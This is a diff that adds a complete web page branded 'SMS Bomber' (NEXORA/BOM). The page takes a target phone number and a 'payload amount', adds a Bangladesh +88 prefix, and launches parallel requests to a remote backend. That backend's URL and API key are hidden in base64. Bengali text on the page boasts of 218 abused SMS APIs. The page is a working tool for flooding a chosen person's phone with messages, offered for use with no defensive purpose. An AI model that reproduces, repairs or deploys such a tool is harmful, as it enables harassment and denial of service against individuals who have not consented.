@@ -1,0 +1,988 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="theme-color" content="#080d18">
+<title>NEXORA SMS — Premium Dashboard</title>
+
+<link rel="preconnect" href="https://sms-sender-1.onrender.com" crossorigin>
+<link rel="dns-prefetch" href="https://sms-sender-1.onrender.com">
+
+<link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+<style>
+:root{
+--bg:#080d18;--surface:#101827;--surface2:#151f30;
+--border:rgba(255,255,255,.075);--text:#f4f7ff;
+--muted:#8793a8;--accent:#6d7cff;--cyan:#35d6d0;
+--green:#24d69a;--red:#ff647c;
+--shadow:0 18px 60px rgba(0,0,0,.22);
+}
+[data-theme="light"]{
+--bg:#f3f5fb;--surface:#fff;--surface2:#f5f7fc;
+--border:rgba(20,35,65,.09);--text:#182238;
+--muted:#78849a;--shadow:0 15px 45px rgba(35,50,85,.08);
+}
+*{box-sizing:border-box;margin:0;padding:0}
+body{
+font-family:Inter,Arial,sans-serif;background:var(--bg);
+color:var(--text);min-height:100vh;
+transition:background .2s,color .2s;overflow-x:hidden;
+-webkit-font-smoothing:antialiased;
+}
+button,input{font:inherit}
+button{cursor:pointer}
+.app{max-width:1050px;margin:auto;padding:25px 20px 40px}
+.header{display:flex;align-items:center;justify-content:space-between;margin-bottom:45px}
+.logo{display:flex;align-items:center;gap:10px;font-size:23px;font-weight:800;letter-spacing:-1px}
+.logo-icon{
+width:39px;height:39px;border-radius:13px;
+display:grid;place-items:center;
+background:linear-gradient(135deg,#637aff,#9271ff);
+color:white;box-shadow:0 5px 20px #637aff40;
+}
+.logo small{display:block;font-size:9px;letter-spacing:2px;color:var(--cyan);margin-top:3px}
+.theme{
+width:43px;height:43px;border:1px solid var(--border);
+background:var(--surface);color:var(--text);
+border-radius:14px;font-size:19px;transition:transform .2s;
+}
+.theme:active{transform:scale(.9)}
+.hero{margin-bottom:27px}
+.eyebrow{color:var(--cyan);font-size:11px;font-weight:700;letter-spacing:2px;margin-bottom:12px}
+.hero h1{font-size:clamp(27px,5vw,39px);letter-spacing:-1.5px;font-weight:800}
+.hero h1 span{
+background:linear-gradient(90deg,#7185ff,#45d8d3);
+background-clip:text;-webkit-background-clip:text;color:transparent;
+}
+.hero p{color:var(--muted);font-size:13px;margin-top:10px;line-height:1.7}
+.layout{display:grid;grid-template-columns:1.15fr .85fr;gap:19px;align-items:start}
+.panel{
+background:var(--surface);border:1px solid var(--border);
+border-radius:21px;padding:24px;box-shadow:var(--shadow);
+position:relative;overflow:hidden;
+contain:layout style;
+}
+.panel::before{
+content:'';position:absolute;top:0;left:0;right:0;height:2px;
+background:linear-gradient(90deg,transparent,var(--accent),var(--cyan),transparent);
+opacity:0;transition:opacity .4s ease;
+}
+.panel.running::before{
+opacity:1;animation:scanLine 1.8s linear infinite;
+}
+@keyframes scanLine{
+0%{transform:translateX(-100%)}
+100%{transform:translateX(100%)}
+}
+.panel-head{display:flex;align-items:center;justify-content:space-between;gap:10px;margin-bottom:23px}
+.panel-title{font-size:16px;font-weight:700}
+.status{
+display:flex;align-items:center;gap:7px;color:var(--green);
+background:#24d69a12;border:1px solid #24d69a25;
+padding:7px 11px;border-radius:30px;font-size:10px;font-weight:700;
+transition:all .3s ease;
+}
+.status.running{
+color:var(--cyan);background:#35d6d012;border-color:#35d6d025;
+}
+.dot{width:7px;height:7px;background:var(--green);border-radius:50%}
+.status.running .dot{
+background:var(--cyan);
+animation:statusPulse 1s ease-in-out infinite;
+}
+@keyframes statusPulse{
+0%,100%{opacity:1;transform:scale(1)}
+50%{opacity:.4;transform:scale(.7)}
+}
+.field{margin-bottom:19px}
+.field label{display:block;font-size:12px;font-weight:600;margin-bottom:9px}
+input{
+width:100%;height:51px;padding:0 15px;border-radius:12px;
+border:1px solid var(--border);background:var(--surface2);
+color:var(--text);outline:none;font-size:14px;
+transition:border .2s,box-shadow .2s;
+}
+input:focus{border-color:var(--accent);box-shadow:0 0 0 3px #7185ff19}
+input::placeholder{color:var(--muted)}
+.primary{
+width:100%;height:51px;border:0;border-radius:13px;
+background:linear-gradient(100deg,#657aff,#876bfa);
+color:white;font-size:13px;font-weight:700;
+box-shadow:0 7px 22px #657aff30;
+transition:transform .18s,filter .18s;
+position:relative;overflow:hidden;
+}
+.primary:hover:not(:disabled){filter:brightness(1.09)}
+.primary:active:not(:disabled){transform:scale(.98)}
+.primary:disabled{opacity:.6;cursor:wait}
+.primary.running::after{
+content:'';position:absolute;inset:0;
+background:linear-gradient(90deg,transparent,rgba(255,255,255,.2),transparent);
+animation:btnShine 1.4s linear infinite;
+}
+@keyframes btnShine{
+0%{transform:translateX(-100%)}
+100%{transform:translateX(100%)}
+}
+.stats{display:grid;grid-template-columns:1fr 1fr;gap:12px}
+.stat{
+padding:17px;border:1px solid var(--border);
+border-radius:15px;background:var(--surface2);min-height:108px;
+transition:border-color .3s,background .3s;
+}
+.stat.pulse{
+animation:statPulse .55s cubic-bezier(.16,1,.3,1);
+}
+@keyframes statPulse{
+0%{transform:scale(1);border-color:var(--border)}
+40%{transform:scale(1.03);border-color:#7185ff66;background:#7185ff0d}
+100%{transform:scale(1);border-color:var(--border)}
+}
+.stat-top{display:flex;align-items:center;justify-content:space-between}
+.stat-name{font-size:11px;color:var(--muted)}
+.stat-icon{
+width:30px;height:30px;display:grid;place-items:center;
+border-radius:10px;background:#7185ff18;color:#8294ff;
+}
+.stat-number{
+font-size:28px;font-weight:800;letter-spacing:-1px;
+margin-top:12px;font-variant-numeric:tabular-nums;
+display:inline-block;will-change:transform;
+}
+.stat-number.bump{animation:numBump .38s cubic-bezier(.34,1.56,.64,1)}
+@keyframes numBump{
+0%{transform:scale(1)}
+50%{transform:scale(1.2)}
+100%{transform:scale(1)}
+}
+.green{color:var(--green)}.red{color:var(--red)}
+.progress-area{margin-top:24px}
+.progress-head{display:flex;justify-content:space-between;align-items:center;margin-bottom:12px;font-size:12px}
+.progress-head span:last-child{color:var(--cyan);font-weight:700}
+.progress-track{height:9px;border-radius:20px;background:var(--surface2);overflow:hidden;position:relative}
+.progress-fill{
+width:0%;height:100%;border-radius:20px;
+background:linear-gradient(90deg,#657aff,#35d6d0);
+transition:width .22s ease;
+position:relative;overflow:hidden;will-change:width;
+}
+.progress-fill.active::after{
+content:'';position:absolute;inset:0;
+background:linear-gradient(90deg,transparent,rgba(255,255,255,.5),transparent);
+animation:shimmer 1.1s linear infinite;
+}
+@keyframes shimmer{
+0%{transform:translateX(-100%)}
+100%{transform:translateX(100%)}
+}
+.progress-info{display:flex;justify-content:space-between;margin-top:10px;color:var(--muted);font-size:10px;font-variant-numeric:tabular-nums}
+.bottom{margin-top:20px;display:flex;align-items:center;justify-content:space-between;gap:10px}
+.demo-label{
+display:inline-flex;align-items:center;gap:6px;color:var(--muted);
+font-size:10px;padding:6px 9px;border-radius:8px;background:var(--surface2);
+}
+.reset{
+border:1px solid var(--border);background:var(--surface2);
+color:var(--text);padding:10px 14px;border-radius:10px;font-size:11px;
+transition:border-color .2s,transform .15s;
+}
+.reset:hover{border-color:var(--accent)}
+.reset:active{transform:scale(.96)}
+
+/* ULTRA COMPACT PREMIUM LOG */
+.activity{
+margin-top:14px;padding-top:10px;
+border-top:1px solid var(--border);
+}
+.activity-head{
+display:flex;align-items:center;justify-content:space-between;
+margin-bottom:7px;
+}
+.activity-title{
+font-size:9px;font-weight:800;letter-spacing:1.2px;
+color:var(--muted);text-transform:uppercase;
+}
+.activity-list{
+display:flex;flex-direction:column;gap:3px;
+contain:layout style;
+}
+.activity-item{
+display:flex;align-items:center;gap:7px;
+height:26px;padding:0 8px;border-radius:6px;
+background:var(--surface2);font-size:9px;
+animation:logSlide .3s cubic-bezier(.16,1,.3,1) both;
+transition:background .18s ease;
+contain:layout style paint;
+}
+.activity-item:hover{background:var(--surface)}
+.activity-dot{
+width:5px;height:5px;border-radius:50%;flex-shrink:0;
+}
+.activity-dot.start{
+background:var(--accent);box-shadow:0 0 6px #7185ff90;
+animation:dotPulse 1.2s ease-in-out infinite;
+}
+@keyframes dotPulse{0%,100%{opacity:1}50%{opacity:.4}}
+.activity-dot.ok{background:var(--green);box-shadow:0 0 6px #24d69a90}
+.activity-dot.err{background:var(--red);box-shadow:0 0 6px #ff647c90}
+.activity-text{
+flex:1;font-size:9px;font-weight:600;color:var(--text);
+white-space:nowrap;overflow:hidden;text-overflow:ellipsis;
+letter-spacing:-.1px;
+}
+.activity-time{
+font-size:8px;font-weight:500;color:var(--muted);
+font-variant-numeric:tabular-nums;flex-shrink:0;
+letter-spacing:.2px;
+}
+.empty{
+padding:9px;text-align:center;color:var(--muted);
+font-size:9px;border:1px dashed var(--border);
+border-radius:6px;opacity:.65;letter-spacing:.3px;
+}
+@keyframes logSlide{
+from{opacity:0;transform:translateY(-4px)}
+to{opacity:1;transform:translateY(0)}
+}
+
+.toast{
+position:fixed;top:18px;left:50%;
+transform:translate(-50%,-100px);
+opacity:0;z-index:10;
+background:var(--surface);border:1px solid var(--border);
+box-shadow:var(--shadow);border-radius:13px;
+padding:13px 18px;font-size:12px;font-weight:600;
+display:flex;align-items:center;gap:10px;
+transition:transform .25s,opacity .25s;
+max-width:calc(100% - 28px);white-space:nowrap;
+}
+.toast.show{transform:translate(-50%,0);opacity:1}
+.toast-icon{color:var(--red);font-size:16px}
+.footer{text-align:center;margin-top:35px;color:var(--muted);font-size:10px}
+
+/* ═══════════════════════════════════════════
+   COMPLETE POPUP — appears from top on success
+   ═══════════════════════════════════════════ */
+.complete-popup{
+position:fixed;
+top:20px;
+left:50%;
+transform:translate(-50%,-140%) scale(.92);
+opacity:0;
+z-index:100;
+display:flex;
+align-items:center;
+gap:14px;
+padding:14px 22px 14px 14px;
+background:var(--surface);
+border:1px solid rgba(36,214,154,.4);
+border-radius:16px;
+box-shadow:
+0 22px 60px rgba(36,214,154,.28),
+0 10px 30px rgba(0,0,0,.35),
+0 0 0 1px rgba(36,214,154,.15) inset;
+transition:transform .55s cubic-bezier(.34,1.56,.64,1),opacity .3s ease;
+max-width:calc(100% - 32px);
+pointer-events:none;
+overflow:hidden;
+}
+.complete-popup::before{
+content:'';
+position:absolute;
+top:0;left:0;right:0;height:2px;
+background:linear-gradient(90deg,transparent,#24d69a,transparent);
+animation:popupGlow 2s linear infinite;
+}
+@keyframes popupGlow{
+0%{transform:translateX(-100%)}
+100%{transform:translateX(100%)}
+}
+.complete-popup.show{
+transform:translate(-50%,0) scale(1);
+opacity:1;
+}
+.complete-icon{
+width:44px;
+height:44px;
+border-radius:12px;
+display:grid;
+place-items:center;
+background:linear-gradient(135deg,#24d69a,#16a34a);
+color:white;
+font-size:22px;
+font-weight:800;
+flex-shrink:0;
+box-shadow:0 6px 20px rgba(36,214,154,.5);
+position:relative;
+}
+.complete-icon::after{
+content:'';
+position:absolute;
+inset:-4px;
+border-radius:14px;
+border:2px solid rgba(36,214,154,.35);
+animation:iconRing 1.4s ease-out infinite;
+}
+@keyframes iconRing{
+0%{transform:scale(.9);opacity:.8}
+100%{transform:scale(1.35);opacity:0}
+}
+.complete-content{
+display:flex;
+flex-direction:column;
+gap:2px;
+min-width:0;
+}
+.complete-title{
+font-size:15px;
+font-weight:800;
+color:var(--green);
+letter-spacing:-.2px;
+line-height:1.1;
+}
+.complete-sub{
+font-size:10px;
+font-weight:500;
+color:var(--muted);
+font-variant-numeric:tabular-nums;
+letter-spacing:.2px;
+white-space:nowrap;
+overflow:hidden;
+text-overflow:ellipsis;
+}
+
+/* Light theme popup */
+[data-theme="light"] .complete-popup{
+box-shadow:
+0 22px 60px rgba(36,214,154,.18),
+0 10px 30px rgba(20,35,65,.12),
+0 0 0 1px rgba(36,214,154,.2) inset;
+}
+
+/* Mobile */
+@media(max-width:680px){
+.app{padding:19px 14px 30px}
+.header{margin-bottom:34px}
+.layout{grid-template-columns:1fr}
+.panel{padding:19px}
+.hero h1{font-size:29px}
+.complete-popup{
+top:12px;
+padding:11px 18px 11px 11px;
+gap:11px;
+}
+.complete-icon{
+width:38px;
+height:38px;
+font-size:19px;
+border-radius:10px;
+}
+.complete-title{font-size:14px}
+.complete-sub{font-size:9px}
+}
+@media(prefers-reduced-motion:reduce){
+*,*::before,*::after{
+animation:none!important;
+transition:none!important;
+}
+}
+</style>
+</head>
+<body>
+
+<div class="toast" id="toast">
+<span class="toast-icon">ⓘ</span>
+<span id="toastText"></span>
+</div>
+
+<!-- ═══ COMPLETE POPUP ═══ -->
+<div class="complete-popup" id="completePopup" role="status" aria-live="polite">
+<div class="complete-icon">✓</div>
+<div class="complete-content">
+<div class="complete-title">Complete</div>
+<div class="complete-sub" id="completeSub">All transmissions delivered</div>
+</div>
+</div>
+
+<div class="app">
+<header class="header">
+<div class="logo">
+<div class="logo-icon">✦</div>
+<div>BOM<small>SMS ENGINE</small></div>
+</div>
+<button class="theme" id="themeToggle" aria-label="Change theme">☾</button>
+</header>
+
+<section class="hero">
+<div class="eyebrow">✦ PREMIUM SIGNAL ENVIRONMENT</div>
+<h1>SMS <span>Bomber.</span></h1>
+<p>অতিরিক্ত লোক একসাথে বোম্বিং করার কারনে মেসেজ কম যেতে পারে..! অনেকসময় নাও যেতে পারে..! কারন এখানে শুধু ২১৮ টি Api আছে...!</p>
+</section>
+   
+<main class="layout">
+<section class="panel" id="transmitPanel">
+<div class="panel-head">
+<div class="panel-title">Transmission Panel</div>
+<div class="status" id="statusBadge"><span class="dot"></span> <span id="statusText">Live</span></div>
+</div>
+
+<div class="field">
+<label for="phone">Target Number</label>
+<input id="phone" type="tel" inputmode="tel"
+autocomplete="tel" maxlength="16" placeholder="018XXXXXXXX">
+</div>
+
+<div class="field">
+<label for="count">Payload Amount</label>
+<input id="count" type="number" min="1" max="100" value="10">
+</div>
+
+<button class="primary" id="start">✦ &nbsp; Launch Attack</button>
+</section>
+
+<section class="panel">
+<div class="panel-head">
+<div class="panel-title">Live Statistics</div>
+<span class="demo-label">● PARALLEL</span>
+</div>
+
+<div class="stats">
+<div class="stat" id="statCompleted">
+<div class="stat-top"><span class="stat-name">Completed</span><span class="stat-icon">✓</span></div>
+<div class="stat-number green" id="completed">0</div>
+</div>
+<div class="stat" id="statFailed">
+<div class="stat-top"><span class="stat-name">Failed</span><span class="stat-icon">×</span></div>
+<div class="stat-number red" id="failed">0</div>
+</div>
+<div class="stat">
+<div class="stat-top"><span class="stat-name">Remaining</span><span class="stat-icon">↗</span></div>
+<div class="stat-number" id="remaining">0</div>
+</div>
+<div class="stat">
+<div class="stat-top"><span class="stat-name">Total</span><span class="stat-icon">▤</span></div>
+<div class="stat-number" id="total">0</div>
+</div>
+</div>
+
+<div class="progress-area">
+<div class="progress-head">
+<span>Overall Progress</span>
+<span id="percent">0%</span>
+</div>
+<div class="progress-track">
+<div class="progress-fill" id="progress"></div>
+</div>
+<div class="progress-info">
+<span id="progressText">Ready to start</span>
+<span id="state">Idle</span>
+</div>
+</div>
+
+<div class="bottom">
+<span class="demo-label">⚡ Zero Throttle</span>
+<button class="reset" id="reset">↻ Reset</button>
+</div>
+
+<div class="activity">
+<div class="activity-head">
+<span class="activity-title">Activity Log</span>
+<span class="demo-label">RECENT</span>
+</div>
+<div class="activity-list" id="activityList">
+<div class="empty">No recent activity</div>
+</div>
+</div>
+</section>
+</main>
+
+<footer class="footer">NEXORA SMS · PREMIUM INTERFACE</footer>
+</div>
+
+<script>
+(function(){
+'use strict';
+
+/* ═══════════════════════════════════════════
+   DOM CACHE
+   ═══════════════════════════════════════════ */
+var $ = function(id){ return document.getElementById(id); };
+var root = document.documentElement;
+
+var el = {
+    phone: $("phone"),
+    count: $("count"),
+    start: $("start"),
+    reset: $("reset"),
+    themeToggle: $("themeToggle"),
+    toast: $("toast"),
+    toastText: $("toastText"),
+    statusBadge: $("statusBadge"),
+    statusText: $("statusText"),
+    panel: $("transmitPanel"),
+    statCompleted: $("statCompleted"),
+    statFailed: $("statFailed"),
+    completed: $("completed"),
+    failed: $("failed"),
+    remaining: $("remaining"),
+    total: $("total"),
+    percent: $("percent"),
+    progress: $("progress"),
+    progressText: $("progressText"),
+    state: $("state"),
+    activityList: $("activityList"),
+    completePopup: $("completePopup"),
+    completeSub: $("completeSub")
+};
+
+/* ═══════════════════════════════════════════
+   API — base64 preserved exactly
+   ═══════════════════════════════════════════ */
+var _base64Url = 'aHR0cHM6Ly9zbXMtc2VuZGVyLTEub25yZW5kZXIuY29tLw';
+var _base64Key = 'U3VTSGlMeDIwMjRTTVM=';
+
+function decodeBase64(s){ try { return atob(s); } catch(e){ return s; } }
+
+var API_BASE = decodeBase64(_base64Url);
+var API_KEY  = decodeBase64(_base64Key);
+
+/* ═══════════════════════════════════════════
+   STATE
+   ═══════════════════════════════════════════ */
+var running = false;
+var generation = 0;
+var runStart = 0;
+var durTimer = null;
+var controller = null;
+var popupTimer = null;
+
+var bSuccess = 0;
+var bFailed = 0;
+var bTotal = 0;
+
+var LOG_MAX = 3;
+var logSlots = [];
+var logWriteIdx = 0;
+var logQueue = [];
+
+/* ═══════════════════════════════════════════
+   UTILS
+   ═══════════════════════════════════════════ */
+function pad(n){ return n < 10 ? '0' + n : '' + n; }
+
+function notify(msg){
+    el.toastText.textContent = msg;
+    el.toast.classList.add("show");
+    clearTimeout(notify._t);
+    notify._t = setTimeout(function(){ el.toast.classList.remove("show"); }, 2200);
+}
+
+function bumpNum(node){
+    node.classList.remove("bump");
+    void node.offsetWidth;
+    node.classList.add("bump");
+}
+
+/* ═══════════════════════════════════════════
+   COMPLETE POPUP — slides from top
+   ═══════════════════════════════════════════ */
+function showCompletePopup(ok, fail, sec){
+    if(!el.completePopup) return;
+
+    var subText;
+    if(ok > 0){
+        subText = ok + " delivered" +
+            (fail > 0 ? " · " + fail + " failed" : "") +
+            " · " + sec + "s";
+    } else {
+        subText = "All " + fail + " failed · " + sec + "s";
+    }
+    el.completeSub.textContent = subText;
+
+    /* Tint border based on outcome */
+    if(ok > 0){
+        el.completePopup.style.borderColor = "rgba(36,214,154,.4)";
+    } else {
+        el.completePopup.style.borderColor = "rgba(255,100,124,.4)";
+    }
+
+    el.completePopup.classList.remove("show");
+    void el.completePopup.offsetWidth;
+    el.completePopup.classList.add("show");
+
+    clearTimeout(popupTimer);
+    popupTimer = setTimeout(function(){
+        el.completePopup.classList.remove("show");
+    }, 4500);
+}
+
+function hideCompletePopup(){
+    if(!el.completePopup) return;
+    clearTimeout(popupTimer);
+    el.completePopup.classList.remove("show");
+}
+
+/* ═══════════════════════════════════════════
+   LOG POOL — 3 reusable rows
+   ═══════════════════════════════════════════ */
+function resetLogPool(){
+    el.activityList.innerHTML = '';
+    logSlots = [];
+    logWriteIdx = 0;
+
+    for(var i = 0; i < LOG_MAX; i++){
+        var item = document.createElement('div');
+        item.className = 'activity-item';
+        item.style.display = 'none';
+
+        var dot = document.createElement('span');
+        dot.className = 'activity-dot';
+
+        var text = document.createElement('span');
+        text.className = 'activity-text';
+
+        var time = document.createElement('span');
+        time.className = 'activity-time';
+
+        item.appendChild(dot);
+        item.appendChild(text);
+        item.appendChild(time);
+        el.activityList.appendChild(item);
+
+        logSlots.push({ el: item, dot: dot, text: text, time: time });
+    }
+}
+
+function addLog(message, type, tsMs){
+    var slot = logSlots[logWriteIdx];
+    if(!slot) return;
+
+    var targetDot = 'activity-dot ' + type;
+    if(slot.dot.className !== targetDot) slot.dot.className = targetDot;
+
+    slot.text.textContent = message;
+
+    var d = tsMs ? new Date(tsMs) : new Date();
+    slot.time.textContent = pad(d.getHours()) + ":" + pad(d.getMinutes()) + ":" + pad(d.getSeconds());
+
+    if(slot.el.style.display === 'none') slot.el.style.display = '';
+
+    if(el.activityList.firstChild !== slot.el){
+        el.activityList.insertBefore(slot.el, el.activityList.firstChild);
+        slot.el.style.animation = 'none';
+        void slot.el.offsetHeight;
+        slot.el.style.animation = '';
+    }
+
+    logWriteIdx = (logWriteIdx + 1) % LOG_MAX;
+}
+
+/* ═══════════════════════════════════════════
+   DIRECT UI UPDATE — no batching, no rAF
+   ═══════════════════════════════════════════ */
+function updateUI(){
+    try {
+        var done = bSuccess + bFailed;
+        var remaining = bTotal - done;
+        var percent = bTotal ? Math.round((done / bTotal) * 100) : 0;
+
+        var okStr = String(bSuccess);
+        var failStr = String(bFailed);
+
+        if(el.completed.textContent !== okStr){
+            el.completed.textContent = okStr;
+            bumpNum(el.completed);
+            el.statCompleted.classList.remove('pulse');
+            void el.statCompleted.offsetWidth;
+            el.statCompleted.classList.add('pulse');
+        }
+        if(el.failed.textContent !== failStr){
+            el.failed.textContent = failStr;
+            bumpNum(el.failed);
+            el.statFailed.classList.remove('pulse');
+            void el.statFailed.offsetWidth;
+            el.statFailed.classList.add('pulse');
+        }
+
+        el.remaining.textContent = remaining;
+        el.percent.textContent = percent + "%";
+        el.progress.style.width = percent + "%";
+        el.progressText.textContent = done + " / " + bTotal + " processed";
+
+        if(logQueue.length){
+            var tail = logQueue.length > LOG_MAX ? logQueue.slice(-LOG_MAX) : logQueue.slice();
+            logQueue.length = 0;
+            for(var i = 0; i < tail.length; i++){
+                addLog(tail[i].msg, tail[i].type, tail[i].ts);
+            }
+        }
+    } catch(e){
+        if(window.console) console.error('UI update error:', e);
+    }
+}
+
+/* ═══════════════════════════════════════════
+   THEME
+   ═══════════════════════════════════════════ */
+el.themeToggle.onclick = function(){
+    var light = root.dataset.theme !== "light";
+    root.dataset.theme = light ? "light" : "dark";
+    el.themeToggle.textContent = light ? "☀" : "☾";
+};
+
+/* ═══════════════════════════════════════════
+   INPUT SANITIZE
+   ═══════════════════════════════════════════ */
+el.phone.addEventListener("input", function(e){
+    var v = e.target.value;
+    var hasPlus = v.charAt(0) === '+';
+    v = v.replace(/[^\d]/g, '');
+    if(v.length > 15){
+        v = v.slice(0, 15);
+        notify("Maximum 15 digits allowed.");
+    }
+    e.target.value = (hasPlus ? '+' : '') + v;
+});
+
+el.count.addEventListener("input", function(e){
+    if(Number(e.target.value) > 100){
+        e.target.value = 100;
+        notify("Maximum count is 100.");
+    }
+});
+
+/* ═══════════════════════════════════════════
+   DURATION TIMER
+   ═══════════════════════════════════════════ */
+function startDurationTimer(){
+    runStart = performance.now();
+    if(durTimer) clearInterval(durTimer);
+    durTimer = setInterval(function(){
+        var t = ((performance.now() - runStart) / 1000).toFixed(1);
+        el.state.textContent = "Running · " + t + "s";
+    }, 100);
+}
+
+function stopDurationTimer(){
+    if(durTimer){ clearInterval(durTimer); durTimer = null; }
+    return ((performance.now() - runStart) / 1000).toFixed(2);
+}
+
+/* ═══════════════════════════════════════════
+   LAUNCH — synchronous UI + instant parallel fire
+   ═══════════════════════════════════════════ */
+async function startBlast(){
+    if(running) return;
+
+    var rawPhone = el.phone.value.trim();
+    var total = Number(el.count.value);
+
+    if(!rawPhone){
+        notify("Enter a target number.");
+        el.phone.focus();
+        return;
+    }
+    if(rawPhone.replace(/\D/g, '').length < 6){
+        notify("Number appears too short.");
+        el.phone.focus();
+        return;
+    }
+    if(!Number.isInteger(total) || total < 1 || total > 100){
+        notify("Count must be between 1 and 100.");
+        el.count.focus();
+        return;
+    }
+
+    /* +88 prefix — original logic */
+    var formatted = rawPhone;
+    if(formatted.indexOf('+88') !== 0){
+        if(formatted.charAt(0) === '0') formatted = '+88' + formatted;
+        else if(formatted.charAt(0) !== '+') formatted = '+88' + formatted;
+    }
+
+    /* Hide any lingering popup */
+    hideCompletePopup();
+
+    /* ══════════════════════════════════════════
+       SYNCHRONOUS UI LOCK — zero awaits
+       ══════════════════════════════════════════ */
+    running = true;
+    var myGen = ++generation;
+    controller = new AbortController();
+
+    el.start.disabled = true;
+    el.start.classList.add('running');
+    el.start.textContent = "Transmitting...";
+    el.statusBadge.classList.add('running');
+    el.statusText.textContent = "Running";
+    el.panel.classList.add('running');
+    el.progress.classList.add('active');
+
+    bSuccess = 0;
+    bFailed = 0;
+    bTotal = total;
+    logQueue = [];
+
+    el.completed.textContent = "0";
+    el.failed.textContent = "0";
+    el.remaining.textContent = total;
+    el.total.textContent = total;
+    el.percent.textContent = "0%";
+    el.progress.style.width = "0%";
+    el.progressText.textContent = "0 / " + total + " processed";
+
+    resetLogPool();
+    addLog("Target · " + formatted, "start", Date.now());
+    startDurationTimer();
+
+    /* Precompute URL ONCE */
+    var query = new URLSearchParams({
+        phone: formatted,
+        rounds: String(total),
+        key: API_KEY
+    }).toString();
+    var runUrl = API_BASE + '?' + query;
+
+    /* Fire all requests in parallel */
+    var promises = new Array(total);
+    var signal = controller.signal;
+
+    for(var i = 0; i < total; i++){
+        (function(idx, t0){
+            promises[idx - 1] = fetch(runUrl, {
+                method: 'GET',
+                headers: { Accept: 'application/json' },
+                cache: 'no-store',
+                signal: signal
+            })
+            .then(function(resp){
+                resp.text().catch(function(){});
+                if(myGen !== generation) return;
+                var elapsed = Math.round(performance.now() - t0);
+
+                if(resp.ok){
+                    bSuccess++;
+                    logQueue.push({
+                        msg: pad(idx) + ' · ' + resp.status + ' · ' + elapsed + 'ms',
+                        type: 'ok',
+                        ts: Date.now()
+                    });
+                } else {
+                    bFailed++;
+                    logQueue.push({
+                        msg: pad(idx) + ' · ' + resp.status + ' · ' + elapsed + 'ms',
+                        type: 'err',
+                        ts: Date.now()
+                    });
+                }
+                updateUI();
+            })
+            .catch(function(err){
+                if(myGen !== generation) return;
+                if(err && err.name === 'AbortError') return;
+                bFailed++;
+                var elapsed = Math.round(performance.now() - t0);
+                var errMsg = (err && err.message) ? err.message.slice(0, 24) : 'ERR';
+                logQueue.push({
+                    msg: pad(idx) + ' · ' + errMsg + ' · ' + elapsed + 'ms',
+                    type: 'err',
+                    ts: Date.now()
+                });
+                updateUI();
+            });
+        })(i + 1, performance.now());
+    }
+
+    await Promise.allSettled(promises);
+    if(myGen !== generation) return;
+
+    updateUI();
+
+    /* ══════════════════════════════════════════
+       SUMMARY + POPUP
+       ══════════════════════════════════════════ */
+    var elapsedSec = stopDurationTimer();
+    var summary = bSuccess + " ok · " + bFailed + " fail";
+    addLog("Done · " + elapsedSec + "s · " + summary, bSuccess > 0 ? "ok" : "err", Date.now());
+
+    el.state.textContent = "Completed · " + elapsedSec + "s";
+    el.progressText.textContent = summary;
+
+    /* 🎯 SHOW COMPLETE POPUP */
+    showCompletePopup(bSuccess, bFailed, elapsedSec);
+
+    /* Unlock */
+    running = false;
+    controller = null;
+    el.start.disabled = false;
+    el.start.classList.remove('running');
+    el.start.textContent = "✦  Launch Transmission";
+    el.statusBadge.classList.remove('running');
+    el.statusText.textContent = "Live";
+    el.panel.classList.remove('running');
+    el.progress.classList.remove('active');
+}
+
+/* ═══════════════════════════════════════════
+   RESET
+   ═══════════════════════════════════════════ */
+el.reset.onclick = function(){
+    if(running){
+        notify("Wait for completion.");
+        return;
+    }
+
+    generation++;
+    if(durTimer){ clearInterval(durTimer); durTimer = null; }
+    hideCompletePopup();
+
+    bSuccess = 0; bFailed = 0; bTotal = 0;
+    logQueue = [];
+    logSlots = [];
+    logWriteIdx = 0;
+
+    el.start.disabled = false;
+    el.start.classList.remove('running');
+    el.start.textContent = "✦  Launch Transmission";
+    el.statusBadge.classList.remove('running');
+    el.statusText.textContent = "Live";
+    el.panel.classList.remove('running');
+    el.progress.classList.remove('active');
+
+    el.completed.textContent = "0";
+    el.failed.textContent = "0";
+    el.remaining.textContent = "0";
+    el.total.textContent = "0";
+    el.percent.textContent = "0%";
+    el.progress.style.width = "0%";
+    el.progressText.textContent = "Ready to start";
+    el.state.textContent = "Idle";
+
+    el.activityList.innerHTML = '<div class="empty">No recent activity</div>';
+    notify("Dashboard reset.");
+};
+
+/* ═══════════════════════════════════════════
+   EVENTS
+   ═══════════════════════════════════════════ */
+el.start.onclick = startBlast;
+
+el.phone.addEventListener("keydown", function(e){
+    if(e.key === "Enter"){
+        e.preventDefault();
+        if(!running) startBlast();
+    }
+});
+
+document.addEventListener("keydown", function(e){
+    if((e.ctrlKey || e.metaKey) && e.key === "Enter"){
+        e.preventDefault();
+        if(!running) startBlast();
+    }
+}, { passive: false });
+
+})();
+</script>
+</body>
+</html>
